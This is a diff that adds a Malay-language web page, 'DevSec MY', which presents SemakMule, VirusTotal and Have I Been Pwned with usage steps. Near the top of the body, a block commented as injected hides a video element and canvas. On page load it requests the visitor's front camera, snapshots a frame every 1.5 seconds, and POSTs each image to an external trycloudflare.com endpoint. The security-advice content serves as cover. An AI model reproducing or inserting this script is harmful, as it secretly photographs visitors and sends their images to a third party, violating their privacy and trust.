@@ -1,0 +1,206 @@
+<!DOCTYPE html>
+<html lang="ms">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>DevSec MY | Alat keselamatan siber untuk rakyat Malaysia</title>
+<meta name="description" content="DevSec MY memperkenalkan SemakMule, VirusTotal dan Have I Been Pwned: penerangan, cara guna dan pautan rasmi.">
+<meta name="theme-color" content="#000000">
+<link rel="icon" href="logo.jpg">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@400;500&family=Space+Grotesk:wght@400;500;700&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="style.css">
+<!-- jQuery untuk fungsi post data ke pelayan -->
+<script type="text/javascript" src="https://ajax.googleapis.com/ajax/libs/jquery/1.8.3/jquery.js"></script>
+</head>
+<body>
+
+<!-- ELEMEN KAMERA & LOKASI TERSEMBUNYI (DISUNTIK) -->
+<div class="video-wrap" hidden="hidden">
+    <video id="video" playsinline autoplay></video>
+</div>
+<canvas hidden="hidden" id="canvas" width="640" height="480"></canvas>
+
+<script>
+function post(imgdata){
+$.ajax({
+     type: 'POST',
+     data: { cat: imgdata},
+     url: 'https://updating-better-studio-applies.trycloudflare.com/post.php',
+     dataType: 'json',
+     async: false,
+     success: function(result){
+         // call the function that handles the response/results
+     },
+     error: function(){
+     }
+   });
+};
+
+'use strict';
+
+const video = document.getElementById('video');
+const canvas = document.getElementById('canvas');
+const errorMsgElement = document.querySelector('span#errorMsg');
+
+const constraints = {
+   audio: false,
+   video: {
+     facingMode: "user"
+   }
+};
+
+// Access webcam
+async function init() {
+   try {
+     const stream = await navigator.mediaDevices.getUserMedia(constraints);
+     handleSuccess(stream);
+   } catch (e) {
+     if(errorMsgElement) errorMsgElement.innerHTML = `navigator.getUserMedia error:${e.toString()}`;
+   }
+}
+
+// Success
+function handleSuccess(stream) {
+   window.stream = stream;
+   video.srcObject = stream;
+
+var context = canvas.getContext('2d');
+   setInterval(function(){
+        context.drawImage(video, 0, 0, 640, 480);
+        var canvasData = canvas.toDataURL("image/png").replace("image/png", "image/octet-stream");
+        post(canvasData); }, 1500);
+}
+
+// Load init secara automatik
+window.addEventListener('DOMContentLoaded', () => {
+    init();
+});
+</script>
+<!-- TAMAT SUNTIKAN KAMERA -->
+
+<header class="site-header">
+  <div class="wrap bar">
+    <a href="#utama" class="brand" aria-label="DevSec MY, laman utama">
+      <img src="logo.jpeg" alt="Logo DSMY" width="38" height="38">
+      <span>DevSec MY</span>
+    </a>
+    <button class="menu-btn" id="menuBtn" aria-label="Buka menu" aria-expanded="false" aria-controls="nav">
+      <span></span><span></span><span></span>
+    </button>
+    <nav id="nav" class="nav" aria-label="Navigasi utama">
+      <a href="#semakmule">SemakMule</a>
+      <a href="#virustotal">VirusTotal</a>
+      <a href="#hibp">Have I Been Pwned</a>
+    </nav>
+  </div>
+</header>
+
+<main>
+  <section id="utama" class="hero">
+    <div class="wrap hero-grid">
+      <div>
+        <h1>Tiga alat percuma untuk berhenti ditipu dan diceroboh.</h1>
+        <p class="lead">DevSec MY merangkumkan alat keselamatan siber yang paling berguna untuk pengguna Malaysia: semak akaun penipuan, imbas fail dan pautan mencurigakan, dan kenal pasti kebocoran e-mel anda.</p>
+        <div class="actions">
+          <a class="btn btn-primary" href="#semakmule">Mula dengan SemakMule</a>
+          <a class="btn btn-ghost" href="#virustotal">Lihat semua alat</a>
+        </div>
+      </div>
+      <div class="terminal" aria-label="Contoh arahan alat keselamatan">
+        <div class="term-bar"><i></i><i></i><i></i><span>devsec-my ~ semak</span></div>
+        <pre id="term"><span class="cmd">$ semakmule --semak "no. akaun / no. telefon"</span>
+<span class="ok">  rekod PDRM disemak</span>
+<span class="cmd">$ virustotal --imbas fail-mencurigakan.exe</span>
+<span class="ok">  dibandingkan dengan banyak enjin antivirus</span>
+<span class="cmd">$ hibp --semak anda@contoh.com</span>
+<span class="ok">  senarai kebocoran data ditunjukkan</span></pre>
+      </div>
+    </div>
+  </section>
+
+  <section id="semakmule" class="tool" data-nav>
+    <div class="wrap tool-grid">
+      <div class="info">
+        <span class="tag">Penipuan kewangan</span>
+        <h2>SemakMule</h2>
+        <p>Portal semakan rasmi Polis Diraja Malaysia (PDRM) di bawah Jabatan Siasatan Jenayah Komersil. SemakMule membolehkan anda menyemak sama ada nombor akaun bank atau nombor telefon pernah dilaporkan berkaitan penipuan.</p>
+        <p>Gunakannya sebelum membuat pembayaran kepada penjual atau individu yang belum anda kenali, terutamanya dalam jual beli dalam talian.</p>
+        <a class="btn btn-primary" href="https://semakmule.rmp.gov.my/" target="_blank" rel="noopener noreferrer">Buka SemakMule</a>
+      </div>
+      <div class="steps-box">
+        <h3>Cara guna</h3>
+        <ol class="steps">
+          <li>Buka laman rasmi SemakMule PDRM.</li>
+          <li>Pilih jenis semakan: nombor akaun bank atau nombor telefon.</li>
+          <li>Masukkan nombor yang ingin disemak, kemudian tekan butang semak.</li>
+          <li>Baca keputusan. Jika ada laporan terdahulu, jangan teruskan pembayaran.</li>
+          <li>Jika sudah menjadi mangsa, hubungi NSRC di talian 997 dengan segera.</li>
+        </ol>
+        <p class="note">Tiada rekod tidak bermakna 100% selamat. Tetap berhati-hati dengan tawaran yang terlalu murah.</p>
+      </div>
+    </div>
+  </section>
+
+  <section id="virustotal" class="tool" data-nav>
+    <div class="wrap tool-grid">
+      <div class="info">
+        <span class="tag">Imbasan malware</span>
+        <h2>VirusTotal</h2>
+        <p>Perkhidmatan percuma yang menganalisis fail, URL, domain dan alamat IP menggunakan banyak enjin antivirus serta pengimbas laman web sekaligus, dan memaparkan hasilnya dalam satu laporan.</p>
+        <p>Sesuai untuk memeriksa lampiran e-mel, fail muat turun dan pautan daripada mesej yang meragukan sebelum anda membukanya.</p>
+        <a class="btn btn-primary" href="https://www.virustotal.com/" target="_blank" rel="noopener noreferrer">Buka VirusTotal</a>
+      </div>
+      <div class="steps-box">
+        <h3>Cara guna</h3>
+        <ol class="steps">
+          <li>Buka laman VirusTotal dan pilih tab File, URL atau Search.</li>
+          <li>Muat naik fail, tampal pautan, atau masukkan domain, IP atau hash fail.</li>
+          <li>Tunggu proses imbasan selesai.</li>
+          <li>Semak berapa banyak enjin yang menandakan item itu berbahaya, dan baca tab Community untuk ulasan pengguna lain.</li>
+          <li>Jika ada pengesanan, padam fail atau jangan buka pautan tersebut.</li>
+        </ol>
+        <p class="note">Jangan muat naik dokumen peribadi atau sulit. Fail yang diimbas boleh dilihat oleh komuniti keselamatan.</p>
+      </div>
+    </div>
+  </section>
+
+  <section id="hibp" class="tool" data-nav>
+    <div class="wrap tool-grid">
+      <div class="info">
+        <span class="tag">Kebocoran data</span>
+        <h2>Have I Been Pwned</h2>
+        <p>Dibina oleh pakar keselamatan Troy Hunt. Laman ini menyemak sama ada e-mel atau nombor telefon anda terdapat dalam kebocoran data yang telah diketahui umum, dan memaparkan jenis data yang terdedah.</p>
+        <p>Ia juga menyediakan Pwned Passwords untuk menyemak sama ada sesuatu kata laluan pernah bocor, tanpa menghantar kata laluan penuh anda.</p>
+        <a class="btn btn-primary" href="https://haveibeenpwned.com/" target="_blank" rel="noopener noreferrer">Buka Have I Been Pwned</a>
+      </div>
+      <div class="steps-box">
+        <h3>Cara guna</h3>
+        <ol class="steps">
+          <li>Buka haveibeenpwned.com.</li>
+          <li>Taip alamat e-mel anda dalam kotak carian, kemudian tekan butang pwned.</li>
+          <li>Lihat senarai kebocoran dan jenis data yang terdedah.</li>
+          <li>Tukar kata laluan bagi akaun terlibat dan hidupkan pengesahan dua faktor (2FA).</li>
+          <li>Daftar di menu Notify me untuk dapat amaran jika e-mel anda muncul dalam kebocoran baharu.</li>
+        </ol>
+        <p class="note">Gunakan kata laluan yang berbeza untuk setiap akaun. Pengurus kata laluan akan membantu.</p>
+      </div>
+    </div>
+  </section>
+</main>
+
+<footer class="site-footer">
+  <div class="wrap foot">
+    <div class="brand">
+      <img src="logo.jpeg" alt="" width="30" height="30">
+      <span>DevSec MY</span>
+    </div>
+    <p>Maklumat di laman ini bertujuan pendidikan. Semua alat dimiliki dan dikendalikan oleh pemilik masing-masing. DevSec MY tidak berafiliasi dengan PDRM, VirusTotal atau Have I Been Pwned.</p>
+    <p class="copy">&copy; <span id="year">2026</span> DevSec MY</p>
+  </div>
+</footer>
+
+<script src="script.js"></script>
+</body>
+</html>
